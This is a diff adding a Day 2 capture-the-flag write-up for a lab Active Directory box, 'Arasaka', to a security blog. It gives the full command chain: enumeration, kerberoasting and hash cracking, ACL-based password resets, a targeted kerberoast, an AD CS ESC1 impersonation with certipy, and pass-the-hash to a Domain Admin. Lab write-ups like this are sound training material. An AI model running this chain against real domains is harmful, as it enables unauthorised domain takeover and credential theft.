@@ -17,6 +17,7 @@ image:
 I'll be keeping every day's writeup in this single post, so check back as the calendar fills up.
 
 - **Day 1** - MartiniAD
+- **Day 2** - Arasaka
 
 ---
 
@@ -203,3 +204,173 @@ krbtgt:aes256-cts-hmac-sha1-96:b2679af0c2283eff6926eda9fcdac99c7bc2b118158df3934
 From here the whole domain is ours, either by dumping the full NTDS or by forging a golden ticket with the `krbtgt` hash.
 
 A nice, clean chain to kick off the calendar: anonymous share credential leak to `mprice` to kerberoast `ATHENA_SVC` to password reuse into the Tier-0 `athena.t0` to DCSync. See you on Day 2.
+
+---
+
+## Day 2 - Arasaka
+
+Arasaka is a Cyberpunk-flavoured single-DC box on the `hacksmarter.local` domain. We're handed a low-privileged account and work our way through a chain of Kerberoasts and ACL abuses across a string of service accounts, before finishing with an AD CS **ESC1** attack to impersonate a Domain Admin.
+
+Starting credentials:
+
+```
+faraday:hacksmarter123
+```
+
+### Recon
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ nmap -p- --min-rate 10000 -sV -Pn 10.1.51.251
+```
+
+```
+PORT     STATE SERVICE           VERSION
+53/tcp   open  domain            Simple DNS Plus
+88/tcp   open  kerberos-sec      Microsoft Windows Kerberos
+135/tcp  open  msrpc             Microsoft Windows RPC
+139/tcp  open  netbios-ssn       Microsoft Windows netbios-ssn
+389/tcp  open  ldap              Microsoft Windows Active Directory LDAP (Domain: hacksmarter.local)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+636/tcp  open  ssl/ldap          Microsoft Windows Active Directory LDAP
+| ssl-cert: Subject: commonName=DC01.hacksmarter.local
+| Issuer: commonName=hacksmarter-DC01-CA/domainComponent=hacksmarter
+3268/tcp open  ldap              Microsoft Windows Active Directory LDAP
+3389/tcp open  ms-wbt-server     Microsoft Terminal Services
+5985/tcp open  http              Microsoft HTTPAPI httpd 2.0
+```
+
+`DC01.hacksmarter.local` on Windows Server 2022. The LDAPS certificate is issued by `hacksmarter-DC01-CA`, so there's an **Active Directory Certificate Services** instance in the domain, worth keeping in mind, it ends up being the way in.
+
+### Enumeration
+
+Collecting BloodHound data with our starting account:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ rusthound-ce -d hacksmarter.local -u faraday -p hacksmarter123 -c All --zip
+[2026-12-07T16:23:41Z INFO  rusthound_ce::ldap] Connected to HACKSMARTER.LOCAL Active Directory!
+[2026-12-07T16:24:13Z INFO  rusthound_ce::objects::enterpriseca] Found 12 enabled certificate templates
+[2026-12-07T16:24:13Z INFO  rusthound_ce::json::maker::common] 16 users parsed!
+
+RustHound-CE Enumeration Completed at 17:24:13 on 12/07/26! Happy Graphing!
+```
+
+`faraday` can read the domain but only has the standard `READ` on `SYSVOL`/`NETLOGON`. Exporting the user list gives us a nice Cyberpunk cast to spray against:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ nxc ldap 10.1.51.251 -u faraday -p hacksmarter123 --users-export users-dc.txt
+LDAP        10.1.51.251     389    DC01             Goro            2025-09-21 16:00:31  Loyal to a fault
+LDAP        10.1.51.251     389    DC01             alt.svc         2025-09-21 16:07:42  Trapped for eternity
+LDAP        10.1.51.251     389    DC01             Yorinobu        2025-09-21 16:12:44
+LDAP        10.1.51.251     389    DC01             Soulkiller.svc  2025-09-21 16:30:13  Certificate managment for soulkiller AI
+LDAP        10.1.51.251     389    DC01             the_emperor     2025-11-06 18:19:03
+```
+
+A spray of the starting password across the list only comes back for `faraday` itself, so no easy reuse here.
+
+### Kerberoasting alt.svc
+
+Hunting for kerberoastable accounts in BloodHound points at `alt.svc`, which carries the SPN `AI/blackwall.hacksmarter.local`:
+
+![alt.svc is kerberoastable](bh-kerberoast-altsvc.png)
+
+Roasting it and cracking the ticket is instant:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ nxc ldap 10.1.51.251 -u faraday -p hacksmarter123 --kerberoasting hash.kirbi
+LDAP        10.1.51.251     389    DC01             [*] sAMAccountName: alt.svc ...
+LDAP        10.1.51.251     389    DC01             $krb5tgs$23$*alt.svc$HACKSMARTER.LOCAL$...
+
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ john -w=/usr/share/Seclists/Passwords/rockyou.txt hash.kirbi
+babygirl1        (?)
+1g 0:00:00:00 DONE (2026-12-07 17:39)
+```
+
+```
+alt.svc:babygirl1
+```
+
+### alt.svc to Yorinobu (GenericAll)
+
+BloodHound shows `alt.svc` has **GenericAll** over `Yorinobu`:
+
+![alt.svc has GenericAll over Yorinobu](bh-altsvc-yorinobu.png)
+
+A targeted kerberoast of `Yorinobu` doesn't crack, so instead we use the GenericAll to just reset the password with `bloodyAD`:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ bloodyAD -d hacksmarter.local -H 10.1.51.251 -u alt.svc -p babygirl1 set password Yorinobu babygirl1
+[+] Password changed successfully!
+```
+
+### Yorinobu to Soulkiller.svc (GenericWrite)
+
+`Yorinobu` in turn has **GenericWrite** over `Soulkiller.svc`:
+
+![Yorinobu has GenericWrite over Soulkiller.svc](bh-yorinobu-soulkiller.png)
+
+This time the targeted kerberoast does crack:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ nxc ldap 10.1.51.251 -u YORINOBU -p babygirl1 --kerberoasting a.txt --targeted-kerberoast SOULKILLER.svc
+LDAP        10.1.51.251     389    DC01             [+] Found 1 enabled users without SPN.
+LDAP        10.1.51.251     389    DC01             [*] sAMAccountName: Soulkiller.svc ...
+LDAP        10.1.51.251     389    DC01             $krb5tgs$23$*Soulkiller.svc$HACKSMARTER.LOCAL$...
+
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ john -w=/usr/share/Seclists/Passwords/rockyou.txt a.txt
+MYpassword123#   (?)
+```
+
+```
+Soulkiller.svc:MYpassword123#
+```
+
+### ADCS ESC1 to Domain Admin
+
+`Soulkiller.svc` ("Certificate managment for soulkiller AI") has **enrollment rights** on a certificate template called `AI_Takeover`:
+
+![Soulkiller.svc can enroll in AI_Takeover](bh-soulkiller-aitakeover.png)
+
+`certipy` confirms the template is vulnerable to **ESC1**, it lets the enrollee supply their own Subject Alternative Name *and* allows client authentication:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ certipy find -u Soulkiller.svc@hacksmarter.local -p 'MYpassword123#' -dc-ip 10.1.51.251 -vulnerable
+```
+
+```
+Template Name : AI_Takeover
+Enabled       : True
+Client Authentication  : True
+Enrollee Supplies Subject : True
+[+] User Enrollable Principals : HACKSMARTER.LOCAL\Soulkiller.svc
+[!] Vulnerabilities : ESC1 - Enrollee supplies subject and template allows client authentication.
+```
+
+ESC1 means we can request a certificate for *any* identity we like. Supplying `the_emperor`'s UPN and SID (grabbed from enumeration) mints us a certificate as that user:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ certipy req -u 'Soulkiller.svc@hacksmarter.local' -p 'MYpassword123#' -dc-ip 10.1.51.251 -target DC01.hacksmarter.local -ca 'hacksmarter-DC01-CA' -template 'AI_Takeover' -upn 'THE_EMPEROR@HACKSMARTER.LOCAL' -sid 'S-1-5-21-3154413470-3340737026-2748725799-1601'
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'THE_EMPEROR@HACKSMARTER.LOCAL'
+[*] Saving certificate and private key to 'the_emperor.pfx'
+```
+
+Authenticating with that certificate gives us a TGT and, via UnPAC-the-hash, `the_emperor`'s NT hash:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ certipy auth -pfx the_emperor.pfx -dc-ip 10.1.51.251
+[*] Using principal: 'the_emperor@hacksmarter.local'
+[*] Got TGT
+[*] Got hash for 'the_emperor@hacksmarter.local': aad3b435b51404eeaad3b435b51404ee:d87640b0d83dc7f90f5f30bd6789b133
+```
+
+`the_emperor` is a Domain Admin, so a quick pass-the-hash over WinRM lands us on the DC to grab the root flag:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Arasaka$ evil-winrm-py -u the_emperor -H d87640b0d83dc7f90f5f30bd6789b133 -i 10.1.51.251
+evil-winrm-py PS C:\Users\the_emperor\Documents> cd \users\administrator\desktop
+evil-winrm-py PS C:\users\administrator\desktop> more root.txt
+fcf1dd0f08d1068a2f151fd2ec5ecf05
+```
+
+Another tidy chain: `faraday` to kerberoast `alt.svc`, GenericAll to reset `Yorinobu`, GenericWrite to roast `Soulkiller.svc`, then AD CS ESC1 to impersonate the Domain Admin `the_emperor`. See you on Day 3.
